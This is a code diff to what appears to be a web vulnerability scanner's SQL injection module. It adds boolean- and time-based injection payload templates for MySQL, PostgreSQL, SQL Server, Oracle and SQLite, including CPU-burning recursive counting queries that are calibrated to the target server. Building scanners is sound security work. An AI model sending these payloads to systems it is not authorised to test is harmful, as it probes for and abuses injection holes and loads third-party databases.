@@ -116,7 +116,7 @@ func (t *tester) run(ctx context.Context) *finding.Finding {
 	}
 	// Time-based inference needs normal responses well under the delay.
 	if t.env.Allows(engine.Intrusive) && b1.Duration < t.env.Settings.TimeDelay/2 {
-		return t.timeBased(ctx)
+		return t.timeBased(ctx, b1.Duration)
 	}
 	return nil
 }
@@ -177,6 +177,18 @@ var boolTemplates = []boolTemplate{
 	{"string", `" AND "{a}"="{b}`},
 	{"string", "') AND ('{a}'='{b}"},
 	{"numeric", ") AND ({a}={b}"},
+	// Inside LIKE '%...%': the pattern stays open on both sides, so the true
+	// condition still matches what the value did.
+	{"like", "%' AND {a}={b} AND '%'='"},
+	// In ORDER BY: the false condition raises an error (a subquery with two
+	// rows, a division by zero, an integer overflow for SQLite), the true one
+	// sorts by a constant, which changes nothing.
+	{"order by", ",(CASE WHEN {a}={b} THEN 1 ELSE (SELECT 1 UNION SELECT 2) END)"},
+	{"order by", ",(CASE WHEN {a}={b} THEN 1 ELSE 1/0 END)"},
+	{"order by", ",(CASE WHEN {a}={b} THEN 1 ELSE ABS(-9223372036854775808) END)"},
+	// A number the database computes (LIMIT 2 -317+317 is LIMIT 2): only SQL
+	// arithmetic makes the true payload behave like the value itself.
+	{"arithmetic", " -{a}+{b}"},
 }
 
 func fill(tmpl string, a, b int) string {
@@ -248,25 +260,77 @@ func (t *tester) booleanBased(ctx context.Context, b1 *httpx.Exchange) *finding.
 	return nil
 }
 
-// timeTemplates are SLEEP-style payloads; {d} is the delay in seconds.
-var timeTemplates = []struct{ dbms, tmpl string }{
+// timeTemplate is a time-based payload: {d} is the delay in seconds, or,
+// for counted templates (count > 0), {n} is a number of iterations of a
+// query that counts ({c}): Oracle (without grants) and SQLite have no sleep
+// function, so the delay is CPU time, calibrated on the server.
+type timeTemplate struct {
+	dbms, tmpl string
+	// count is the iteration count of the calibration request: about 0.3s
+	// on a server of the lab's speed.
+	count int
+}
+
+// counters are the counting queries counted templates use.
+var counters = map[string]string{
+	"Oracle": "(WITH c(x) AS (SELECT 1 FROM DUAL UNION ALL SELECT x+1 FROM c WHERE x<{n}) SELECT COUNT(*) FROM c)",
+	"SQLite": "(WITH RECURSIVE c(x) AS (SELECT 1 UNION ALL SELECT x+1 FROM c WHERE x<{n}) SELECT count(*) FROM c)",
+}
+
+// timeTemplates are the time-based payloads, in the contexts the lab
+// (test/labs/sqli) validates: numbers, strings, inside parentheses and
+// function calls, INSERT values, ORDER BY, and LIMIT.
+var timeTemplates = []timeTemplate{
 	// MySQL's SLEEP() in a WHERE clause runs once per row examined (minutes
 	// on a table scan) or never (no row matches); in a derived table it runs
 	// once, whatever the rows.
-	{"MySQL", " AND (SELECT 1 FROM (SELECT SLEEP({d}))x)"},
-	{"MySQL", "' AND (SELECT 1 FROM (SELECT SLEEP({d}))x) AND '1'='1"},
-	{"MySQL", `" AND (SELECT 1 FROM (SELECT SLEEP({d}))x) AND "1"="1`},
-	{"MySQL", "' AND (SELECT 1 FROM (SELECT SLEEP({d}))x)-- -"},
-	{"MySQL", "') AND (SELECT 1 FROM (SELECT SLEEP({d}))x) AND ('1'='1"},
-	{"PostgreSQL", " AND 1=(SELECT 1 FROM PG_SLEEP({d}))"},
-	{"PostgreSQL", "' AND 1=(SELECT 1 FROM PG_SLEEP({d}))-- -"},
-	{"PostgreSQL", "';SELECT PG_SLEEP({d})-- -"},
-	{"Microsoft SQL Server", " WAITFOR DELAY '0:0:{d}'-- -"},
-	{"Microsoft SQL Server", "';WAITFOR DELAY '0:0:{d}'-- -"},
+	{dbms: "MySQL", tmpl: " AND (SELECT 1 FROM (SELECT SLEEP({d}))x)"},
+	{dbms: "MySQL", tmpl: "' AND (SELECT 1 FROM (SELECT SLEEP({d}))x) AND '1'='1"},
+	{dbms: "MySQL", tmpl: `" AND (SELECT 1 FROM (SELECT SLEEP({d}))x) AND "1"="1`},
+	{dbms: "MySQL", tmpl: "' AND (SELECT 1 FROM (SELECT SLEEP({d}))x)-- -"},
+	{dbms: "MySQL", tmpl: "') AND (SELECT 1 FROM (SELECT SLEEP({d}))x) AND ('1'='1"},
+	// A string comparison: in an INSERT's VALUES, strict mode rejects
+	// 'home' AND ... (it converts 'home' to a number) before the sleep.
+	{dbms: "MySQL", tmpl: "'=(SELECT 'yw' FROM (SELECT SLEEP({d}))x) AND '1'='1"},
+	{dbms: "PostgreSQL", tmpl: " AND 1=(SELECT 1 FROM PG_SLEEP({d}))"},
+	{dbms: "PostgreSQL", tmpl: "' AND 1=(SELECT 1 FROM PG_SLEEP({d}))-- -"},
+	{dbms: "PostgreSQL", tmpl: "') AND 1=(SELECT 1 FROM PG_SLEEP({d})) AND ('1'='1"},
+	{dbms: "PostgreSQL", tmpl: ") AND 1=(SELECT 1 FROM PG_SLEEP({d})) AND (1=1"},
+	{dbms: "PostgreSQL", tmpl: "'||(SELECT '' FROM PG_SLEEP({d}))||'"},
+	{dbms: "PostgreSQL", tmpl: ",(SELECT 1 FROM PG_SLEEP({d}))"},
+	{dbms: "PostgreSQL", tmpl: " +(SELECT 0 FROM PG_SLEEP({d}))"},
+	{dbms: "PostgreSQL", tmpl: "';SELECT PG_SLEEP({d})-- -"},
+	{dbms: "PostgreSQL", tmpl: "');SELECT PG_SLEEP({d})-- -"},
+	{dbms: "Microsoft SQL Server", tmpl: " WAITFOR DELAY '0:0:{d}'-- -"},
+	{dbms: "Microsoft SQL Server", tmpl: "';WAITFOR DELAY '0:0:{d}'-- -"},
+	{dbms: "Microsoft SQL Server", tmpl: ");WAITFOR DELAY '0:0:{d}'-- -"},
+	{dbms: "Microsoft SQL Server", tmpl: "');WAITFOR DELAY '0:0:{d}'-- -"},
+	{dbms: "Oracle", count: 250000, tmpl: " AND {n}={c}"},
+	{dbms: "Oracle", count: 250000, tmpl: "' AND {n}={c} AND '1'='1"},
+	{dbms: "Oracle", count: 250000, tmpl: "') AND {n}={c} AND ('1'='1"},
+	{dbms: "Oracle", count: 250000, tmpl: ") AND {n}={c} AND (1=1"},
+	{dbms: "Oracle", count: 250000, tmpl: "'||(SELECT '' FROM DUAL WHERE {n}={c})||'"},
+	{dbms: "Oracle", count: 250000, tmpl: " +({n}-{c})"},
+	{dbms: "Oracle", count: 250000, tmpl: ",{c}"},
+	{dbms: "SQLite", count: 4000000, tmpl: " AND {n}={c}"},
+	{dbms: "SQLite", count: 4000000, tmpl: "' AND {n}={c} AND '1'='1"},
+	{dbms: "SQLite", count: 4000000, tmpl: `" AND {n}={c} AND "1"="1`},
+	{dbms: "SQLite", count: 4000000, tmpl: "') AND {n}={c} AND ('1'='1"},
+	{dbms: "SQLite", count: 4000000, tmpl: ") AND {n}={c} AND (1=1"},
+	{dbms: "SQLite", count: 4000000, tmpl: "'||(SELECT '' WHERE {n}={c})||'"},
+	{dbms: "SQLite", count: 4000000, tmpl: " +({n}-{c})"},
+	{dbms: "SQLite", count: 4000000, tmpl: ",{c}"},
+}
+
+// counted fills a counted template for n iterations.
+func (tt timeTemplate) counted(n int) string {
+	c := strings.ReplaceAll(counters[tt.dbms], "{n}", strconv.Itoa(n))
+	return strings.NewReplacer("{c}", c, "{n}", strconv.Itoa(n)).Replace(tt.tmpl)
 }
 
 // profileDBMS maps time-template DBMS names to stack profile databases.
-var profileDBMS = map[string]string{"MySQL": "mysql", "PostgreSQL": "postgresql", "Microsoft SQL Server": "mssql"}
+var profileDBMS = map[string]string{"MySQL": "mysql", "PostgreSQL": "postgresql", "Microsoft SQL Server": "mssql",
+	"Oracle": "oracle", "SQLite": "sqlite"}
 
 // languageDBMS are weaker hints, used when no database has been seen: the
 // database a language is most often paired with.
@@ -277,7 +341,7 @@ var languageDBMS = map[string]string{"php": "MySQL", "aspnet": "Microsoft SQL Se
 // pairs with) first. Nothing is dropped: an error message from one backend
 // does not rule out another, and finding the injection matters more than
 // the requests saved.
-func orderedTimeTemplates(p *stack.Profile) []struct{ dbms, tmpl string } {
+func orderedTimeTemplates(p *stack.Profile) []timeTemplate {
 	rank := func(dbms string) int {
 		if p.Has(stack.Database, profileDBMS[dbms], stack.Tentative) {
 			return 0
@@ -290,16 +354,41 @@ func orderedTimeTemplates(p *stack.Profile) []struct{ dbms, tmpl string } {
 		return 2
 	}
 	out := slices.Clone(timeTemplates)
-	slices.SortStableFunc(out, func(a, b struct{ dbms, tmpl string }) int { return rank(a.dbms) - rank(b.dbms) })
+	slices.SortStableFunc(out, func(a, b timeTemplate) int { return rank(a.dbms) - rank(b.dbms) })
 	return out
 }
 
-func (t *tester) timeBased(ctx context.Context) *finding.Finding {
+// countedMinGain is how much slower than the original value a counted
+// template's calibration request must be to be worth confirming.
+const countedMinGain = 150 * time.Millisecond
+
+func (t *tester) timeBased(ctx context.Context, base time.Duration) *finding.Finding {
 	for _, tt := range orderedTimeTemplates(stack.Of(t.env)) {
 		var last *httpx.Exchange
 		var lastPayload string
+		fill := func(secs int) string { return strings.ReplaceAll(tt.tmpl, "{d}", strconv.Itoa(secs)) }
+		delay := t.env.Settings.TimeDelay
+		if tt.count > 0 {
+			// Calibrate: how many iterations make a second on this server.
+			// A template that doesn't slow the response is dropped after
+			// this one request.
+			cal, err := t.send(ctx, tt.counted(tt.count))
+			if err != nil || cal.Duration-base < countedMinGain {
+				continue
+			}
+			perSec := float64(tt.count) / (cal.Duration - base).Seconds()
+			fill = func(secs int) string {
+				if secs == 0 {
+					return tt.counted(1)
+				}
+				return tt.counted(int(perSec * float64(secs) * 1.3))
+			}
+			// One second: a counted delay is CPU time on the database, and
+			// Oracle's grows faster than the count.
+			delay = time.Second
+		}
 		send := func(ctx context.Context, secs int) (time.Duration, error) {
-			p := strings.ReplaceAll(tt.tmpl, "{d}", strconv.Itoa(secs))
+			p := fill(secs)
 			ex, err := t.send(ctx, p)
 			if err != nil {
 				return 0, err
@@ -309,16 +398,20 @@ func (t *tester) timeBased(ctx context.Context) *finding.Finding {
 			}
 			return ex.Duration, nil // excludes rate-limiter waits
 		}
-		res, ok, err := inject.ConfirmDelay(ctx, t.env.Settings.TimeDelay, send)
+		res, ok, err := inject.ConfirmDelay(ctx, delay, send)
 		if err != nil || !ok {
 			continue
 		}
-		return t.finding("time-based", lastPayload, finding.ConfidenceFirm, last, map[string]string{
+		data := map[string]string{
 			"dbms":     tt.dbms,
 			"timings":  formatTimings(res.Observed),
 			"delay_s":  strconv.Itoa(res.Seconds),
 			"template": tt.tmpl,
-		})
+		}
+		if tt.count > 0 {
+			data["delay"] = "counted: a query counting rows, calibrated to the server (no sleep function is available)"
+		}
+		return t.finding("time-based", lastPayload, finding.ConfidenceFirm, last, data)
 	}
 	return nil
 }
